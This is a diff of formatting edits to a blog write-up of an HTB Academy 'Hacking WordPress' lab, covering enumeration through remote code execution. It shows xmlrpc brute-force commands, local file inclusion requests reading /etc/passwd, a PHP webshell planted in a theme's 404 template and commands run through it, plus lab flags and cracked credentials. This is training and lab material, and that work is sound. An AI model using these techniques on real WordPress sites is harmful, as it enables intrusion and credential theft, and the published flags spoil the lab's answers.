@@ -62,7 +62,7 @@ This module explores the complete WordPress attack lifecycle. We perform detaile
 masta/inc/flag.txt
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/hacking-wordpress/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 ### User Enumeration
@@ -80,7 +80,7 @@ curl http://blog.inlanefreight.com/wp-json/wp/v2/users | jq
 ```
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/hacking-wordpress/p002_01.png)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 
 ### Login
@@ -104,7 +104,7 @@ curl -X POST `http://<target-IP>:<target-port>/xmlrpc.php` \
 ```
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/hacking-wordpress/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 
 ### WPScan Enumeration
@@ -136,10 +136,10 @@ cat output.txt | grep photo-gallery
 ```
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/hacking-wordpress/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/hacking-wordpress/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 ### Exploiting a Vulnerable Plugin
@@ -159,7 +159,7 @@ masta/inc/campaign/count_of_send.php?pl=/etc/passwd | grep
 bash
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/hacking-wordpress/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 
 ### Attacking WordPress Users
@@ -182,10 +182,10 @@ rockyou.txt --url http://`<target-IP>`:`<target-port>`
 *
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/hacking-wordpress/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/hacking-wordpress/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 ### Remote Code Execution (RCE) via the Theme Editor
@@ -197,7 +197,7 @@ rockyou.txt --url http://`<target-IP>`:`<target-port>`
 
 #### Technical Methodology & Exploit Execution:
 
-lets login:
+let's login:
 `http://<target-IP>:<target-port>/wp-admin`
 
 
@@ -208,10 +208,10 @@ And select the page '404 Template' and insert the webshell:
 system($_GET['cmd']);
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/hacking-wordpress/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/hacking-wordpress/p007_02.png)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 
 And update the file.
@@ -221,10 +221,10 @@ All we have to do is to access the
 user/flag.txt
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/hacking-wordpress/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/hacking-wordpress/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 ### Capstone: Skills Assessment
@@ -247,16 +247,16 @@ We will link blog.inlanefreight.local to the target-IP in /etc/hosts as well:
 And re-enter the sub-domain:
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/hacking-wordpress/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/hacking-wordpress/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/hacking-wordpress/p009_03.jpg)
-*_Figure 9.3 — Lab execution and output verification (Page 9)_*
+*Figure 9.3 — Lab execution and output verification (Page 9)*
 
 
-Now lets run a scan on it, and save the output in output.txt:
+Now let's run a scan on it, and save the output in output.txt:
 ```bash
 wpscan --url http://blog.inlanefreight.local --enumerate --
 api-token <api-token> > output.txt
@@ -269,16 +269,16 @@ And open the file:
 *
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/hacking-wordpress/p010_01.png)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/hacking-wordpress/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/hacking-wordpress/p010_03.jpg)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.4 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/hacking-wordpress/p010_04.jpg)
-*_Figure 10.4 — Lab execution and output verification (Page 10)_*
+*Figure 10.4 — Lab execution and output verification (Page 10)*
 
 
 > **Lab Question (Page 11)**: Identify the WordPress theme in use.
@@ -291,29 +291,33 @@ And open the file:
 on the same 'output.txt' – we filter for 'theme':
 
 
-Question: Submit the contents of the flag file in the directory with directory
-listing enabled.
-Answer: HTB{d1sabl3_d1r3ct0ry_l1st1ng!}
-Method: we will use dirbuster, and the wordlist
+> **Lab Question**: Submit the contents of the flag file in the directory with directory listing enabled.
+>
+> **Flag / Answer**: `HTB{d1sabl3_d1r3ct0ry_l1st1ng!}`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will use dirbuster, and the wordlist
 '/usr/share/seclists/Discovery/Web-Content/directory-list-2.3-small.txt':
 
 →
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/hacking-wordpress/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/hacking-wordpress/p011_02.png)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
-The flag was found in '/wp-content/uploads/upload.txt. lets enter it:
+The flag was found in '/wp-content/uploads/upload.txt. let's enter it:
 `http://blog.inlanefreight.local/wp-content/uploads/upload_flag.txt`
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/hacking-wordpress/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/hacking-wordpress/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 
 > **Lab Question (Page 13)**: Identify the only non-admin WordPress user. (Format: `<first-name>` `<last-name>`)
@@ -327,17 +331,21 @@ in the wp-scan output.txt generated in the previous questions, we
 look for the user's section:
 
 
-Question: Use a vulnerable plugin to download a file containing a flag value via
-an unauthenticated file download.
-Answer: HTB{unauTh_d0wn10ad!}
-Method: we look in output.txt for plugins, and notice it uses the plugin 'email-
+> **Lab Question**: Use a vulnerable plugin to download a file containing a flag value via an unauthenticated file download.
+>
+> **Flag / Answer**: `HTB{unauTh_d0wn10ad!}`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We look in output.txt for plugins, and notice it uses the plugin 'email-
 subscribers'
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/hacking-wordpress/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/hacking-wordpress/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 
 Now, looking for vulnerabilities of the plugin:
@@ -346,10 +354,10 @@ Now, looking for vulnerabilities of the plugin:
 We go to this following link, and find the following poc:
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/hacking-wordpress/p014_01.png)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/hacking-wordpress/p014_02.png)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 
 > **Lab Question (Page 15)**: What is the version number of the plugin vulnerable to an LFI?
@@ -364,13 +372,13 @@ we look in the output.txt content:
 Site-Editor plugin version 1.1.1 is LFI vulnerable
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/hacking-wordpress/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/hacking-wordpress/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/hacking-wordpress/p015_03.png)
-*_Figure 15.3 — Lab execution and output verification (Page 15)_*
+*Figure 15.3 — Lab execution and output verification (Page 15)*
 
 
 > **Lab Question (Page 16)**: Use the LFI to identify a system user whose name starts with the letter "f".
@@ -384,15 +392,18 @@ we use the local file inclusion (LFI) vulnerability found in the previous
 question:
 ```bash
 curl -s "http://blog.inlanefreight.local/wp-content/plugins/site-
-editor/editor/extensions/pagebuilder/includes/ajax_shortcode
+editor/editor/extensions/pagebuilder/includes/ajax_shortcode _pattern.php?ajax_path=/etc/passwd" | grep '/bash'
 ```
-_pattern.php?ajax_path=/etc/passwd" | grep '/bash'
 
 
-Question: Obtain a shell on the system and submit the contents of the flag in
-the /home/erika directory.
-Answer: HTB{w0rdPr355_4SS3ssm3n7}
-Method: Lets bruteforce Erika password using rockyou.txt In the same manner
+> **Lab Question**: Obtain a shell on the system and submit the contents of the flag in the /home/erika directory.
+>
+> **Flag / Answer**: `HTB{w0rdPr355_4SS3ssm3n7}`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Let's bruteforce Erika password using rockyou.txt In the same manner
 we did in 'Attacking WordPress Users' section:
 ```bash
 wpscan --password-attack xmlrpc -t 20 -U erika -P
@@ -406,16 +417,16 @@ rockyou.txt --url http://blog.inlanefreight.local
 The credentials are Erika:010203
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/hacking-wordpress/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/hacking-wordpress/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/hacking-wordpress/p016_03.jpg)
-*_Figure 16.3 — Lab execution and output verification (Page 16)_*
+*Figure 16.3 — Lab execution and output verification (Page 16)*
 
 
-Now lets login to Erika's account:
+Now let's login to Erika's account:
 
 `http://blog.inlanefreight.local/wp-login.php`
 and enter the credentials:
@@ -431,18 +442,17 @@ curl http://blog.inlanefreight.local/wp-content/themes/twentyseventeen/404.php?c
 
 Then request for the flag – 'd0ecaeee3a61e7dd23e0e5e4a67d603c_flag.txt':
 ```bash
-curl http://blog.inlanefreight.local/wp-content/themes/twentyseventeen/404.php?cmd=cat%20/home/erika
-/d0ecaeee3a61e7dd23e0e5e4a67d603c_flag.txt
+curl http://blog.inlanefreight.local/wp-content/themes/twentyseventeen/404.php?cmd=cat%20/home/erika /d0ecaeee3a61e7dd23e0e5e4a67d603c_flag.txt
 ```
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/hacking-wordpress/p017_01.png)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/hacking-wordpress/p017_02.jpg)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/hacking-wordpress/p017_03.jpg)
-*_Figure 17.3 — Lab execution and output verification (Page 17)_*
+*Figure 17.3 — Lab execution and output verification (Page 17)*
 
 
 ---
